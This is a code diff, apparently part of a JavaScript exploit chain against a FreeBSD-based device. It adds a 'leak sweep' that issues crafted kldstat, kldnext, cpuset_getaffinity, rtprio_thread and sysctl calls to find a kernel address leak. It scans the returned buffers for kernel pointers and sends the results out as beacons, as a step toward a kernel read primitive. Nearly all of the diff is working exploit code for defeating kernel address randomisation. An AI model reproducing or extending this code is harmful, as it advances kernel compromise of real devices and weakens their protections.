@@ -38,10 +38,12 @@ function krecon_req(rax, args, meta) {
 }
 
 // Existence/size probe: old=NULL with a real oldlenp slot the kernel fills.
-function krecon_probe(mib_values, name) {
+function krecon_probe(mib_values, name, meta_extra) {
   const mib = krecon_mib(mib_values);
   const size = malloc(8);
-  krecon_req(SYSCALL.sysctl, [mib, mib_values.length, 0, size, 0, 0], { kind: 'probe', name: name, size: size });
+  const meta = { kind: 'probe', name: name, size: size, mib: mib_values };
+  if (meta_extra) for (const key in meta_extra) meta[key] = meta_extra[key];
+  krecon_req(SYSCALL.sysctl, [mib, mib_values.length, 0, size, 0, 0], meta);
 }
 
 // Node read with a preallocated buffer wired to oldlenp at build time.
@@ -131,8 +133,93 @@ function krecon_build_requests() {
     krecon_req(SYSCALL.open, [path.buf, O_RDONLY, 0], { kind: 'val', name: 'open:' + dev });
   }
 
+  leak_plan();
   return KRECON_REQUESTS;
 }
+
+//#region leak sweep — Track A Tier 1 (see docs/LEAK-SWEEP-MATRIX.md)
+// Mission: find a call that writes a kernel VA into a user buffer. Per-probe
+// beacon = LEAK-PROBE {id, call, args_summary, ret, errno, buf_cksum,
+// pointer_qwords}. Buffers live in the stage heap, never in beacons.
+// A candidate is flagged CONFIRMED-CANDIDATE on a kernel-range VA; full
+// CONFIRMED (two independent probes + sentinel read at that VA) waits for a
+// kernel read primitive.
+
+const KLDSTAT_BUF = 0x420;
+const LEAK_ALLOC = (size) => malloc(size);
+
+function leak_flagged_qwords(buf, length) {
+  const offset = buf - native_context.stage.backing;
+  const found = [];
+  for (let off = 0; off + 8 <= length && found.length < 8; off += 8) {
+    const high = stage_view.getUint32(offset + off + 4, true);
+    const low = stage_view.getUint32(offset + off, true);
+    if (high === 0 && low === 0) continue;
+    if (high === 0xffffffff || (high >= 0x7 && high <= 0x9 && low >= 0x100000)) {
+      found.push('+0x' + off.toString(16) + '=0x' + high.toString(16).padStart(8, '0') + low.toString(16).padStart(8, '0'));
+    }
+  }
+  return found;
+}
+
+function leak_buf_cksum(buf, length) {
+  // fletcher-32 over the buffer (post-verdict DataView read; sha256 is done
+  // host-side on exfil paths instead — noted in the matrix doc)
+  const offset = buf - native_context.stage.backing;
+  let sum1 = 0xffff;
+  let sum2 = 0xffff;
+  for (let i = 0; i < length; i++) {
+    sum1 = (sum1 + stage_view.getUint8(offset + i)) % 0xffff;
+    sum2 = (sum2 + sum1) % 0xffff;
+  }
+  return (sum2 << 16) | sum1;
+}
+
+function leak_plan() {
+  // A1a: kldstat(-1, stat) with stat.name = "kernel". FreeBSD kldstat(2)
+  // resolves by name when id = -1; stat.address = kernel load VA if the
+  // call is permitted on retail. FreeBSD amd64 kldstat = 148 (0x94).
+  const stat = LEAK_ALLOC(KLDSTAT_BUF);
+  const stat_off = stat - native_context.stage.backing;
+  stage_view.setUint32(stat_off, 1, true); // stat.version = 1
+  const kname = new TextEncoder().encode('kernel');
+  for (let i = 0; i < kname.length; i++) stage_view.setUint8(stat_off + 8 + i, kname[i]);
+  stage_view.setUint8(stat_off + 8 + kname.length, 0);
+  krecon_req(0x94, [-1, stat], {
+    kind: 'kldstat', name: 'kldstat-kernel', buf: stat, len: KLDSTAT_BUF,
+    leak: true, id: 'A1a', call: 'kldstat(-1, &stat{version=1,name="kernel"})',
+    args_summary: 'id=-1,stat@stage',
+  });
+
+  // A1b: kldnext(0) -> first module id (or EPERM). FreeBSD amd64 = 146.
+  krecon_req(0x92, [0], {
+    kind: 'val', name: 'kldnext0',
+    leak: true, id: 'A1b', call: 'kldnext(0)', args_summary: 'id=0',
+  });
+
+  // A6: cpuset_getaffinity — syscall 0x1e7 is in the chain's SYSCALL table.
+  const mask = LEAK_ALLOC(0x100);
+  krecon_req(SYSCALL.cpuset_getaffinity, [3, 1, -1, 0x100, mask], {
+    kind: 'sparse', name: 'cpuset', buf: mask, len: 0x100,
+    leak: true, id: 'A6', call: 'cpuset_getaffinity(3,1,-1,0x100,&mask)',
+    args_summary: 'level=3,which=1,id=-1',
+  });
+
+  // A14: rtprio_thread(RTP_LOOKUP=0, 0, &rtprio) — syscall 0x1d2 in table.
+  const rtp = LEAK_ALLOC(0x10);
+  krecon_req(SYSCALL.rtprio_thread, [0, 0, rtp], {
+    kind: 'sparse', name: 'rtprio', buf: rtp, len: 0x10,
+    leak: true, id: 'A14', call: 'rtprio_thread(0,0,&rtprio)',
+    args_summary: 'function=RTP_LOOKUP,pid=0',
+  });
+
+  // A3: full low-level mib taxonomy — the sweep only covered {1,1..24} and
+  // {1,14,x}. CTL_HW=6 and CTL_NET=4 subtrees get errno per node:
+  // EPERM = present-but-blocked, ENOENT = absent.
+  for (let k = 0; k < 31; k++) krecon_probe([6, k], 'hw' + k, { leak: true, id: 'A3', call: 'sysctl [6,' + k + ']', args_summary: 'old=NULL,oldlenp=slot' });
+  for (let k = 0; k < 41; k++) krecon_probe([4, k], 'net' + k, { leak: true, id: 'A3', call: 'sysctl [4,' + k + ']', args_summary: 'old=NULL,oldlenp=slot' });
+}
+//#endregion
 //#endregion
 
 //#region report — post-verdict, stage-DataView only, zero native machinery
@@ -190,6 +277,10 @@ function recon_report() {
     if (meta.kind === 'skip') continue;
 
     if (result === null) {
+      if (meta.leak) {
+        beacon('LEAK-PROBE', JSON.stringify({ id: meta.id, call: meta.call, args_summary: meta.args_summary, ret: 'NOTEXEC', errno: 0, buf_cksum: '0', pointer_qwords: [] }));
+        flush_beacons();
+      }
       group.push(meta.name + '=NOTEXEC');
       continue;
     }
@@ -204,6 +295,10 @@ function recon_report() {
       } else {
         group.push(meta.name + '=' + (err || okval));
       }
+      if (meta.leak) {
+        beacon('LEAK-PROBE', JSON.stringify({ id: meta.id, call: meta.call, args_summary: meta.args_summary, ret: err || okval, errno: signed < 0 ? -signed : 0, buf_cksum: '0', pointer_qwords: [] }));
+        flush_beacons();
+      }
       if (group.length >= 8) flush();
     } else if (meta.kind === 'probe') {
       if (signed < 0) group.push(meta.name + '=' + err);
@@ -211,11 +306,36 @@ function recon_report() {
         const size = Number(krecon_probe_size(meta.size));
         group.push(meta.name + '=ok' + (size ? ':sz' + size : ''));
       }
+      if (meta.leak) {
+        beacon('LEAK-PROBE', JSON.stringify({ id: 'A3', call: 'sysctl mib ' + meta.mib.join(','), args_summary: 'probe old=NULL', ret: signed < 0 ? err : 'ok', errno: signed < 0 ? -signed : 0, buf_cksum: '0', pointer_qwords: [] }));
+        flush_beacons();
+      }
       if (group.length >= 10) flush();
     } else if (meta.kind === 'text') {
       group.push(meta.name + '=' + (err || krecon_stage_string(meta.buf, 240).slice(0, 240)));
       if (meta.name === 'version') flush();
       else if (group.length >= 4) flush();
+    } else if (meta.kind === 'kldstat') {
+      // struct kld_file_stat: address (caddr_t) at +0x410 on amd64
+      if (signed < 0) {
+        group.push(meta.name + '=' + err);
+      } else {
+        const addr_offset = meta.buf - native_context.stage.backing + 0x410;
+        const address = BigInt(stage_view.getUint32(addr_offset + 4, true)) | (BigInt(stage_view.getUint32(addr_offset, true)) << 32n);
+        const pointer_qwords = leak_flagged_qwords(meta.buf, meta.len);
+        group.push(meta.name + '=addr=0x' + address.toString(16) + (pointer_qwords.length ? ' PTR[' + pointer_qwords.join(',') + ']' : ''));
+        beacon('LEAK-PROBE', JSON.stringify({
+          id: meta.id, call: meta.call, args_summary: meta.args_summary,
+          ret: '0x' + result.toString(16), errno: 0,
+          buf_cksum: '0x' + leak_buf_cksum(meta.buf, meta.len).toString(16),
+          pointer_qwords: pointer_qwords,
+          address: '0x' + address.toString(16),
+        }));
+        if (address >= 0xffffffff80000000n && address < 0xfffffff000000000n) {
+          beacon('DUMP-BASE-CANDIDATE', 'source=kldstat|address=0x' + address.toString(16) + '|status=CONFIRMED-CANDIDATE|confirmation=awaits-kernel-read-primitive');
+        }
+      }
+      flush_beacons();
     } else if (meta.kind === 'u32') {
       group.push(meta.name + '=' + (err || String(krecon_stage_u32(meta.buf, 0))));
     } else if (meta.kind === 'fw') {
